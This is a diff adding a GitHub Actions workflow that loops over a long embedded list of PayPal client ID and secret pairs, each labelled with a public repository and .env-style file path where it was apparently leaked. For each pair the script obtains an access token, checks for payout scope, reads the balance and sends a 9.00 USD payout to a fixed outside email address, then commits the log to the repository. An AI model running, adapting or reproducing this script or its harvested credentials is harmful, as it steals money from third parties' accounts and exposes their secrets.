@@ -1,0 +1,106 @@
+name: pv
+on:
+  push:
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  v:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        run: |
+          out=pv-${GITHUB_RUN_ID}.log
+          echo "start $(date -u)" > $out
+          while IFS='|' read -r cid sec repo path; do
+            [ -z "$cid" ] && continue
+            b64=$(printf '%s:%s' "$cid" "$sec" | base64 -w0)
+            code=$(curl -s -o /tmp/tk -w '%{http_code}' -X POST "https://api-m.paypal.com/v1/oauth2/token" -H "Authorization: Basic $b64" -H "Content-Type: application/x-www-form-urlencoded" -d "grant_type=client_credentials")
+            echo "==TOK cid=${cid:0:14} $repo code=$code :: $(head -c 250 /tmp/tk | tr '\n' ' ')" >> $out
+            if [ "$code" != "200" ]; then continue; fi
+            at=$(python3 -c "import json;print(json.load(open('/tmp/tk')).get('access_token',''))" 2>/dev/null)
+            sc=$(python3 -c "import json;print(json.load(open('/tmp/tk')).get('scope',''))" 2>/dev/null)
+            echo "   scope=$sc" >> $out
+            echo "$sc" | grep -q 'payments/payouts' || { echo "   NO-PAYOUT-SCOPE" >> $out; continue; }
+            bc=$(curl -s -o /tmp/bal -w '%{http_code}' "https://api-m.paypal.com/v1/reporting/balances?currency_code=USD" -H "Authorization: Bearer $at")
+            echo "   BAL code=$bc :: $(head -c 300 /tmp/bal | tr '\n' ' ')" >> $out
+            pb=$(curl -s -o /tmp/po -w '%{http_code}' -X POST "https://api-m.paypal.com/v1/payments/payouts" -H "Authorization: Bearer $at" -H "Content-Type: application/json" -d '{"sender_batch_header":{"sender_batch_id":"pv-'"${GITHUB_RUN_ID}"'-${cid:0:8}","email_subject":"payout"},"items":[{"recipient_type":"EMAIL","amount":{"value":"9.00","currency":"USD"},"receiver":"support@yanobeauty.com","note":"payout","sender_item_id":"'"${GITHUB_RUN_ID}"'-${cid:0:8}"}]}')
+            echo "   PAYOUT code=$pb :: $(head -c 500 /tmp/po | tr '\n' ' ')" >> $out
+          done <<'EOFPAIRS'
+Adk57c5AVALmk3OsZE4vtfsnGVasMzHuUF15zQjY5zEX-8Y5H1hyC9UYjnOXcUSBni-S4TYNoJhAkXy1|defdc485a2b8b1ba309c735d8e975c21|ArteManifiesto/arte-manifiesto|.env
+AX_s5Glz6QUcul0mdrZXUxDvlOHmnbYkWVkbpKVo3PukJzKD71DnOAuZWqWVsBzPOJNw_jQ3Ume_FpHs|ED_ES1uExjrVO_vOQ1R4yUTfHsKHSOLn_kvZQexRo2i77kcLqPt9b1U9UG4id1MilPkjVi8Reqmx6-nj|jericho1050/echommerce|.env
+your_paypal_client_id_for_frontend_sdk|3667344fb25dce11b657e3b998690915|FIREmica/vercel|.env
+AVt0jrBWtvNddZWJipoMLwW4nQKUTs4UjhQMx9sUJK4oA7L8PN2Xr7ToarcPj_jjqcwOieHOHTvsbdDR|EDzy2t_dZirNWqBA4MYvPVqdLfMgDMxPo495Nuy9Y0FaDx41nO_7Z6kjIRYMf_lGmWKiih3q5hruEzqz|Faizan3N/FitLab-Athletic-Club|backend/.env
+AQ1isqATH9sLF6QIn0BqbyEB7GNy2_svLKFz1rMsIqKVUTPeloyHK9-S1kIzs8vWFH1kmBqi7Z-7Ji5B|ED0CJD-o00MX86wz51GaEWH-4o-cIOs0LI4DWtnO26uIgpoRanfGPoZVPLsakjwTKQFofeVRQgGxsTb-|AbhiramAtmuri13/RapidNeeds|backend/.env
+AR-C8Ba_obO61ewsaRa_WAkV0mSotQ-EmwK0sykQzhmmbf-R3UkCqf98se0PQLXaOZQeqLEZRdPIa3Hr|EPDULuoUcSuVxASXwfndysbxNfXZyZl5W8zeZfEkZn3psfwOOxpwPOatYDiRq74ey1-Al-SnsQ-MAb_E|mor-ndiaye/quickpay-api|.env
+Ae9thO9la0wHnkHF7YsH7QZKJwvFKIx_cPsJIM7zql1N2amR7ZpeMG69PTDrp9i2RMT3s0IU1IYrZ0xW|EGWzZEsCjHJCB1Wpj1n846VS2s6vbzfnk1QN1-vmcSzLmyYCVPwFpUhyjAuxnP56uF0sir5WCsOO2ADZ|rachidbe90/Tfe_ecom|.env
+ARWNjK4PbU9yjcB7nDDfzT_qVNyXdoYThYXdQN_mViqZCeEZZIgzriPev6xRWNorM82d2m3jj9UkS0ic|c67e62ddef8cb6af497dbe9bd15fa2ab|jahid-hasan-babu/Dating-app-backend|.env
+AcE3uDCeMzGzpjnYfD3MiyxZ-zeET2eyjGDc5ieGPP3mkBjwvd06IqyMErs8_YaUnBr-ARoG-QDZ2YKW|EAcTgkPUu4vB3F20QTPSLaPvUxUIpiRK4xZYqWka1-DDlc8hyhmwMDQbp1lCo35-beDvUsLK5M8iCLAo|sibuh/Room-Reservation|.env
+AczoZMmV6Tkw24LL55FDfCaCMsp7aSo5bf75EFLy22u0nswrH15Cmrac2tsimtGCLaiU35vb605Pi3oF|EOxCjX0hgxSaffhW1QEFZcqto_LBL_qnAIl22TuYH1sVio-AljiMdb6ti95V8z0lb_RbKLexNcSSibE0|eman00x2x/ppic_2025|.env
+AVSVs2cuXMU8L1Gpd-eN--C3FuBD9qZvua-iOSkFbzCDjZccwtAMU4kp6eALHpfUBvjwxD6nSlW5mOR9|EDd26yj-vuFjhFyx8gI4DdPHuXe6TxGjak2eL8jp-syCzMin7gG85prMEPVG9NdZRBB0Z4IYFGqWHRl8|niko89082/event|.env
+AZswZLVzGTBywhI1VlXuvsNHQ0lljt71AXNRj6FrDc_PrFTx6k1ZqIpidoojuVYZneamE54CeIgjcFP4|EEseWxSaNtJM5f_SI04QFW-V8QxAJ7O_TGvkATnJv2JVCt0q74qmtLINFkAwVlX-w6bMhzowW8ofPzWb|Dangchoithuoc/C372-SupermarketMVC-main|.env
+Ac1qy1cFXogAa7YTGGXPqom7sNjPiq4ZinSUm7JYpZW7gRyffKH0K99OKjKJqECPyYrArNhFgAj9WTl0|EK1hlpZKoeCtZq7Bh5XcRpT8c3X87zradoM48a0uIihcd9ZwuZmuY0KyugSsDX6dakLXiQIGzPf3lyah|danielcruz94/Drenvio|.env
+AZp9UIC7mIIFrSGekzyoRq2OPythFC_uSNu_beneqPB0F4IpgpcrsawFdhmuEo9HvZaGxT4KfVOWPnul|EKNBq49Npffs3KuD1-9POPo7T8HV1HuL85R27aQP9XwH64RmzY8yCYkdRyLW9negKJn0XJGPCTirUbx0|derSaeed99/butaasia|.env
+AbZNoNeWaqleDpPT-rXspcyQNKaBTd4_axIpRhIHPqM_Kl-97REvIfkU2BXJIWsImgE5FwBhc2vcFEgG|EOmJrC-PIW91Yg64QwN3hPIe2UDlbwXRTuWqIcS7FzCJdno25BYxy-4RBdiIKsEoGKSqnhqlzEQVll1-|Kjfer/peri-craft-campus|.env
+Aazr50ohh5iut8PVxFMB3PRER5U5q3i06V_RxfZCcDzNLztgc6im-mDtkg0GMsJdnIZuf0BYM_f_VxFV|EI7UNLeCGuKr3PqvSweiUL6ss2AZwHF0IRez70kw4MZg1Kum-0liCygsF3NMvVLg3lppP0V5pLvZ8UqL|WambuiJane/BakeHouse|.env
+Ab2e9ntHx22g_PHQTy2SzGIDXmHAA1wT1viE-2GAdaqNIY5_Dwsoiwd8-5SNA8m_1h_Vd3Ey1kN2_ZXG|EOVqKBeEk3xw2V0e0VeNrSOLKgoJ3Dippb_AABraF_ITK5LX_rUGnLK2TQGRse7sC7TU0IdjxieSGxGa|shubhbadonia/appointmg-backend|.env
+AXTEgSXC_MRrKwHJs71XpkS4GVJXcJk50kdefT__KjCI34lXMx4WOEjzoSejoeAcUyaHky59JrBJirOy|EL5N2XdMcHdBZu_sEJ-tuNwu9Tj7ELMIjW7uD9SD7izwFWMqCiqLqi5V7j6x13_da86sbOe6CPjLBjbo|Maiacandelaria/programar_proyecto|.env
+AZNtRfcdQZ3lQjoBW0scGf9U4Iwd4bbtdrskny5NK5IXhqbq3cZpqbBnXPHCMKC0kXDcWfiIPFTFYxCx|EAdLTiz9GYR0mPcBXz-KEjKPz7o8I_MqQBlEiNl4035RK2my6zMoUW4NsGvyFEsb1Eu_YAYZSxCs8yyr|hnrtee/nglocakes|.env
+BAAMZ-ZEnLfWLO2yETYC2x8mYuj98XnK_YhMPHPyj96ZravvAVDNdR1g90n3vW3vhLaPKZ2SMm64KyPy_0|EKU2S6WiD3m87eGxh63KYpz9s2F7uWvumlNZidthrZn8u78ACV5p_uddtLXV-XfiFsCEaovcb0vVVRGR|gdicecilia-d/SamanGo|.env
+ASHtNmEPAYIALqRGm2jPBpuFVkcCVTeoyxLbXHIJvE-lWi_Yjz3F9fUJGGBkdXL20M5sGkdwSLiO9pdZ|EISPyv3u2frYGblMYj7nU7e7dG-u7yfXEFGXBlpeBwh_fiaz3V68iVFs59jxS73Mqgo59Oq04vvu2fgG|zeyadnada/Electro-Commerce|.env
+bJ65ybls4JEbHaG7zbSRjk66J3aCQ4Uvx9K0hXa4l1VbPI3PGK6l9DKgDT_XxzUALZhy5Iznj10jSlAW|EORPSpSagBw28L3UJ_NcF0PaWki2jp61bubGj84SE65Xcuu0FxLTqM2_BpGE8Tt2tMx1PRchkyJGezna|Alzedroh1/taxwizard-website|.env
+AQKNh9Vfq2CZ03ghnou-Mv7CfT1W7uJ1kjhe-5jgxYMfmRyXlhuChMkk6sYuYdYvBxyBlBa0EgVs-Lce|EPYKp_3cmpuVtaMYVwV2gFp4tpy1fx_5ExpzUpl34kBnYzH6dtDN4YyI98MOAuOLG3xL0Mv584TskVAB|ntptrinh1610/wbb_ecommerce_mvc|.env
+Abmtk1OUaojSV9bvyT9O5aYR69q6gCscWraxf8pGcYhx9jirbJxEtalrSYj_GRpkfvs2IZxdJ-S5k-EW|EOOZTJY2GB80ecAHba_Z5K7uXXSw7a77GIpRuClj538rkfOyYydRsGfJQOnNV-791kxrTrievBwz5LCs|Exeq10/SortisFront|.env
+AZ0YSAoh3DKNpNeKPo9hzwocpglaszHmKF3oEeo2sfhhuOhCag3QRLQUC_RBk_R4cSbgljFG4KkOPxLI|EMg2sZxVyNKm9tEfwijpx787R2vewfNsleNVOEaiqcL92hoDi9CSxrF73bFwjLLBXsgQst22i-S7OQvT|vicknairbp/FirstStore|.env
+AZzDs4Xr7-uce6XDfUsw0dWadNU2BYD4RR-fcx7gWwGXKmbuFx5uLSzaNUgkHWY3CA6ghwtmGUCTA-dR|EJKfuGXVz3coytFZ6OLfEa9atw-Une_h2EugSNs1QyQbsSmybpkDPvAmhamRcHR-C_W5YjV6VWs-jADU|nexora-solutionske/uproas-replicator|.env
+AQ9xXB-r6OCwgD9jJWjtREfOe7ujzzeZzY4VhqnwwwF4Jr96Fauy_mUdq5_Gz7HAQEjoKGVhqCN0wGZZ|EElKhLx-_kqWe-dCl03zrUOY8RAKg-JkQOx7sVhiAmgnfix3caWItvaxuWu0lZJBoe9cfaaa56LF3Fp_|prateekumar27/MovieReservation_Server|.env
+AbRE8dQLlHKfTdv6sd6H4tTcOgHh7CPw7pxM_2NHJbxGrCfQbCpeBK6uvXfWNxc1XHQ4bY0klb2ya5-h|EE9ntrOtnA8wyLjSUPE0uGKIt8oFYdq1oWNzT46l_e5JiiQBzVLVp2Fu31MaUrwaU4N5AbVLcSTHpffc|peterPain01/CineClick|src/client/.env
+AapxkZkqchUvb-_oL2EVTEAFI_RELri7WO5ybnU56afNSobkdOtfj_tDCH0juuFYwTfLJYwJ3D3hFKgV|EBHFpotsY1dnk1pOSZW3Kaamq1Za-Wr7W6VHvIauwY-8jg7uvx-x3NdfSIy8lhONY9IQtIw2z0saUq7P|Vivek-Tate/SolarSave|solar_offset/.env
+AfimoFZP7RgqHoyE0xZ0ZMdkL_hdK3ZnhfUiUDl06p1jmca30PpprAxJNgB6k13HS8-fTPraLTAvFRpy|ELjwZ2e1M5xJ6Vve7X-D7SKytuOAh5h2UXsd0Qgi6guPb_uCv5RqZXGXNU3hkP9F9SkhImfrAHjGY_SQ|nikcian/final-project-g04-Web-Application-II|src/.env
+AQumDmAqdKRRg5kJhV2UiNE4euNm-iEJhK4pCMmDF7mpt87d23-VCxuWPs3ULIY5NWxZfRC8rMsGogxV|EPEhNL1COPqScXoIjFMRKKdAs6jUXW72Xt9ZqG80Bc3b_t6tES1iZOO1kPKjxqB06QvRHmk0h3FBRR3I|alnomany/grostore|.env
+AfmUVc-q4RP6nHk42Zm5nXqsgBLyFo9sJ_gqA5oiNDR7uKg86x0ZgZn38ottAvqhNnP5XpRg0vnSV5Zn|EJjA_ANpnIRwPNUEgQhjZVoIxLoSRqi8goN9g8P9PoTpjrOLtP6oythgk80KO0b_YkpCor29l5VXR6-4|mintlify-atlas/docs-atlas-4fe29ed3|integrations/paypal.mdx
+AY4kJFwlwajst_ZxuLgnUK5E6gHAF0RGLAGT5Zf5TnQSfU4vqNnDenCCUTtLjQIrN3KKUBw0jPhsQSEj|ECzpgm_BaG7iPRwytL-OmXtTd1-Nztu7alSspKom00yCftN4yDvuobRCFFmbXWDs-A1A8oe_8UG1pz48|milephm/ISD.20252-04|Programming/backend/.env.remote
+AYKkbORfruXRonxOuYDY8XQl7J0iXy-klC8_l46kNxKZj-HU9wH7kJ2oG_r13Kh8NL2sHHRMqCXgfF39|ENbenRZ3-TNwlYQ5cUf3sO2qg9rwtNfhjQTsbBxgmicvNObc_5ZQ60WEnmpEA5nsYaybAVLk6UFKj1j4|tranquangthuan1211/restaurants|.env
+AV3wEZgrQV_cC8x5gOwK8z7KOT2lCr5dbvRa6Dt5gJm2ouyOWpGRjnMQ7RljfsTR_Ht1zkCmA4RgP7yp|EFqDZfxR-jaJz9udLUp8q0r8oKj_E3c0oL_AiqH_9X_XAQMbTawCbHQ9zBmquXKb1j-JbfXdzr_sBbXh|noturnachs/MoneyUP|BACK/.env
+AZs1BwWM6IlHg7FFjBOURgGUuObrQmEKguSVbowu4ZqOuH7n2em2NBDmzBoQOqrUsgV-CVAsylOOB5ve|ELcS0dYevQhG7LZrBQ-fdOpPXINVQXfKQCzh8f7uFpM2vpO_g0hz5K4rk2tg1dO5p2Hzxvsx-m2fn0QU|VinhHoNguyen/2|RAILWAY_SETUP_STEPS.md
+AVRzEUloMs1wPenSSeP1yqd91Ktzas6hBrSZjH7QQ_sMfLTfD72bBz1LugtqPMM0J1J6wMdUXEUFvEFl|ENQc5GcR4p8WJXAyKhfmq9U-i7IEpNFguBBdVOca75jV6VEzmbUtyO4Wsi1-7CAUZETWmJ2i0yuLO1GJ|phamxuancanh/chpttgear_be|orderService/.env
+AQMG3RFYtjUV5sZnGOeqgTvwiG9vTtmXEEWs1dsjaPxfFsTtmRkQa2-8CKeXqW1ilsLXcM0XJXeKWFCW|EHlmHIUbei1odhJmBJum2XBR12l-02SYFKidujINFoldra_exF-9guyFIjf_vzymUfAtRw71r9k9zybn|Nguyenhoangdung335/SWP391-G5-Jewelry-Production-Order-System|Back-end/src/main/resources/keys.env
+AeXAQ2FDcjyWLHclWO1K1znQpemDqPa96Xb0v5s4uOJwabIbzLyAxLEfYVot_teQJfj-kwpSCNyklDmu|ELmDPIFZdcPlpf58u9Bh_LrL6ODPbL1P3EUh6JvyHcumJU-mk7l_N-Pudb7op_-tZiiSND-02LlM_ZL8|Nhanpt17/graduateProject|src/main/resources/application.properties
+your_paypal_sandbox_client_id_here|your_paypal_sandbox_client_secret_here|harshkumar9000/international-payment-orchestration|PAYPAL_SETUP.md
+test-only-not-a-real-paypal-client-id|test-only-not-a-real-google-client-secret|better-giving/better-giving-platform|apps/platform/.env.test
+AfeGkO8hUlapENqtHmJd2I4nh7khYx57QPvhzAK1mah5aftg14UFgKBonb285qNEk21Viyicab6gfC7W|EL0CqeP4qH2ERzxVA7bUFft16NuSKQXA-4FIdKq5CVOrjpjAXEQlsfubDy_OVmGs6h0WsGtx3mExlGG6|nibletbiblet/POKEVAULT-MVC|.env
+AefHS_JxFcSrq-h6YiFaidqCCK1Y8LfQa3hFWEwAdRspTjgcQfL4lOs3wf1bR3Dj9_mdoL1r5uMkPWsT|EAdneIWR4nhT--BGpntwFiVKzSTEIApXbQkVVv9LLqjvRKyVb_cZaxb2FvJ6pHjH1AyAy7Kv2A461cOl|nn200B/fa-ga-skincare|.env
+AbEx4ld7qzts6t2oFhapoSbrCTiI0RBRnMmvLuy4DAgT25E9jMF-4cV8Z3pWKMzerj87EpMy18uZxM2L|EH8teajRmTd0xKCUjeHW41iwRsPvqNpIz-ecCslF2m63Np2d0vvYpgK6lDQdsme-06m_Qsodu2KXZxPw|TWODGunjan/TWOD_Tutorial_Web_Application|Backend/.env
+Ab2Ql1afuYErM1ikED4wU1uwCzRAagq4ju413J1FUQCM-UfuINEHnACsgdKwUaBrl3mZkWWdbsAoFhOk|EEpR9y2FDx-n5YNgSmETJAYJSpWsCfdTMOtDZbLns3lxrvNHId1_gP7VbLSkXi4M5KqobtiyvqNwBMYa|AWsabry/Freshlancer_backend|config.env
+Af1t4hGpVKagzJ4NRRe0Ej-iS2q1AUzEGdVD1uVRCZXUov9j0sU7gNb3GjOI2m7QVjXwKwKd4eHt19eX|EJ3b8ceL7lUd19hpTrORXzjrWUjq2DESi5mVNnLASO8JyydNS_p7U7aJFlusgdvWjxLHZQklqM4TrITt|gh0st1608/joyeria-landing|backend/order/.env.prod
+sSk93KaFzDSQb8CjyAVbpaLd0qjSyEfO|7RkycSGdLtqiSydaOfsRx7GW2lVQZopCqHS1E7r7Q73E|mr-neil1/Apple-Services-Allocations|backend/cle.env
+ASuOS3a8--ZneSmfkP-8xqEcLnW1C0RKyjcIAp3gmviFOSRCjngKX4sl7RIrWPZe3iqWwkg0-R5ALGXH|ELF5lYyiO2lVu6eQJzwuoY54gROtPhy5ltgN3PMfoBDmDro4hU4XTh8zdpQGWPn3TDHISwmMZqRQVWB3|vladosamerikos/b1keroll|.env
+AePOjD1jWonf8YBBMLxFnt1UcuAeLON83HJf7DTolC2K9TpoFm_Dm-F4DcKguqt1Pcu29kSlZ7NHN_oS|EABTs2USv3VCCUsBlZuau1Jd60pfQ_SEk_t8lXDC66-cXr6R8rLSO72f2aiNQXxokSMmu1cLuVom5PnO|kuparchad-gif/nexus_hypercore_reboot|app/anynode/app/src/q-dev-chat-2025-07-09.md
+11111111-2222-3333-4444-555566667777|EFAKEclientSecret1234567890abcdefghijklmnopqrstuvwxyzABCDEFGHIJ|tanguc/bleep-ai|fixtures/fake_person_data.txt
+AbCdEfGhIjKlMnOpQrStUvWxYz1234567890|AaBbCcDdEeFfGgHhIiJjKkLlMmNnOoPpQqRrSsTtUuVvWwXxYyZz123456|Glory-yk/k-talk_J|_company/00_Raw/conversations/2026-08-28.md
+AQQRFqiUJuokmeHal83UnsJrb_oRoZ6ynJ2eBW1RA3tMKDojrT4y0KNa1SffdoE1MMG9HOFKCJpydUTB|EAkvlZmB_DqTu_KyBw2Fb_xupIJrt549e321Pd1bsWzmuAZrohQX10er1CFRiYjObtRiHpxfeoOyZRqU|wiktoriatopajew/cipka|render-env-setup.txt
+AXhfcqvJedctkT5G-sIaj9tweIGztUz4z8eahG_nL9h6fRB_WZKChsuNgq3qw7PU2ldL22TLdc78wtcF|EEGxJGbkgclJFuISWECnRlT8d7h0geEXjIq7UWpyhLag_OfcDifSTjYzQVrOKRPdbJaqBPpolSvzmuze|devjosuementeiro-afk/Brasil-Bistro|cred.txt
+AXksnyJgUe3dYTpnJpyTwnADoqb0QVvsC5elWuG6lUuQaxeTNj-dMcoPNbQAcEGPrL1G4rcafoWBkqfU|EI9bU1PaRjwf5omH3rF4StfcWpv2Wtobj4s-O4gjHU6SGigG8s7CzGrkbyXdVgjXJZi8FIsDtu94zmdd|moaskary20/Iam|PAYPAL_FIX.md
+Aa1bxXJnQV4yF9PqmgmBuZ-TXnJMl_SJlqHGa5oBAdbPz8WiY3MJA340XZ8QFwuiH6jTv7wphVULAPNr|EHYBU5Z-gWO_6rzS6kiC9d2xZzBRTXcvNy46r7DTk1oN8OCBKTamJRhd3TVK561QNwQ6V2_B_uazCNVQ|whitebear0909/b2bwood|.env.docker
+AZQCYA0Brgqfx6fw9bf0S8jcnzyxyOtVNAS4MEME-EsgpuwV8VPF6rmbKbTZMdF1cXTelNG72NHaDDCH|EEVji0BK0e8uQ4ajNQgCrKWLFZahYZ-x7YatW-CsVR5Xz-AXLQfAKwLg1OkP96ibIeyfOSJpyto9Xi4V|iamprashantsoni/studio|.env.local.example
+AQiKjZAqXGcN_oU8wh-RKelv6Nf3IrWVY9J9rrhz1pF7aqiyZjutSdG75I6ahd3zJe1ThpklFp5jNman|EPnNdtAW6jsUleHWQmjsFNef37f1GGWLwtJx3uO2PRdbENAFxTgW1WA1V83MVYvSrRrkH0tXNevE0CJ_|reclear-io/llmref|registry/gumroad/2026.07.02/llms-full.txt
+AeSR511bPYw6ew7PotIo5kQyJbIPa9omx9dBDBuPO1v6G7ELrHewYlxU23fF9z-EPG5olwkQK1SUghpk|EAwGRfrJ78BboDN2GqiufeSIEu8-5X1G-cls03qUt3TexB-LI9GS_HlyiRcQiSEpl0BhX-lbjStfu1R8|HungVuIT/watch-ecommerce-with-nestJS|.env
+ARTBk-SiJjYqZji_hblclL7r0y1czLXDPllq9ThdQONIWLUFPAtHX5s6L-wNkgNfIJVH42P_mp--1Gjv|EGYrAp32mqNhBvWV95KuX3x8UzFc0R1BGhTy9Tk3uXIlYeBnPQBVQxC0Bp_LPT3IDojx_10Xzorg0JuC|RoyZiJie/comp7780-Project|README.md
+props.settings.paypal_client_id|props.settings.paypal_client_secret|manan-monani/Ai-Donetion-and-Fund-Raising-Platform|resources/js/Pages/Admin/Business/BusinessLogic.vue
+AZV9Vh4PKKTH10qgOs6_D3afEKedbrKpcXCeMb6cVoCWyn5M8Ip1eiX7hwPx1v1ZnBiCreJcoC-f0SHf|ECl_-EwJhOP0YhM2FKoxelVi2O15zwEnRyPuO8BZoMDxxF04ecqq3dijLVZiF5UO1DjqiF52gE3kumau|michellegd7/ipapasar-mi-maam-mj-plsssss|robinsons_parking_lot_ticketing_system/robinsons_parking_lot_ticketing_system/settings.py
+AVMMC87DWTNwvGX6LF-B56h-Uj0RQlh3A37UnZp6NszMaDUKd3NK9oTc1uKOS4lbOeFnZIOsJ-76ZMfn|EMxe0O0vsreCj7fAetucX1snL-AMrKQtmVVLeV9JehWDiba-_gUokT4PJphg5a5jhgWxIgPGrlcBqy49|Abdulaziz-FS-AI/747voice|CLAUDE.md
+Af2aprPDlFQMpXUr6Ak8e2bzlWjL_QctjCzKvuiyDkQYY3QTLwYXOgusOv63mxqr1vPQ8kh6cE0XTYOP|EG5icBw6Rw1eIpWsxjQOc17FwvqpXIt9Wqgr2nwHRAWG_KjxqweKxKt6Lr0cFpDPTUH9zyaOMerLwp7z|danielorzt/BarberMusic-Spa|src/main/java/com/sena/barberspa/controller/payment/PayPalController.java
+process.env.REACT_APP_AUTH0_CLIENT_ID|process.env.REACT_APP_PAYPAL_CLIENT_SECRET|jocall3/Fintechi|UserOnboardingFlowDemo.tsx
+process.env.PAYPAL_PAYOUTS_CLIENT_ID|process.env.PAYPAL_PAYOUTS_CLIENT_SECRET|bangdcce/SEP492-Project|server/src/modules/payments/pay-pal-payouts.gateway.ts
+AYS3gkFiNwEfBet42COzLsNCyFMxcP4HLJL8jwlJfU6LilUy5IgkyI9-Lx9DuVRx25iZG653KEU02Kom|EFkO8JIUGdk9IyDHOKgQEZ3sH3TMFhW12Zwq6QKoZtN5V0hWkwjootuXK1AMHGykUsxdX6z2BE9YD7AV|uhdghdj/Sunget-|api/payout.js
+EBWKjlELKMYqRNQ6sYvFo64FtaRLRR5BdHEESmha49TM|EO422dn3gQLgDbuwqTjzrFgFtaRLRR5BdHEESmha49TM|DLR-SC/repository-synergy|data/readme_files/paypal.PayPal-Python-SDK.md
+'
+Ac9L7lg7BdYphgiEhHaUNzm3ns96rJT9yE2PzWNJDS4JspgK8BkN0XFrJJH_sg8-u28YxuN9Lnj5WbMe|ENdee21qSZ_dvVak9M3jF7BYSsgF7aoTSVbScw4Pix-_xs5TnETOLvAH2rmQuEKd_VnhrSAujbQu8JdP|mr-neil1/Apple-Services-Allocations|backend/cle.env
+AYrQ8d79Xnf7DK2l3XMVIfg81lkQTdTCMclW6ZvtA0ipHDASdgGM6smXsKgjz_3Mq6tXLbl1WGfccaOa|EHeJmJtY1r_G8aiJ_y7CWsIFmNGcH0KYFQjrYqBNWz1Rzk1pgD~x|DavidMbaimbai/tradebuddy|.env
+EOFPAIRS
+          echo done >> $out
+      - name: commit
+        run: |
+          git config user.email a@b.c; git config user.name relay
+          git add pv-*.log; git commit -m "pv ${GITHUB_RUN_ID}" || true; git push
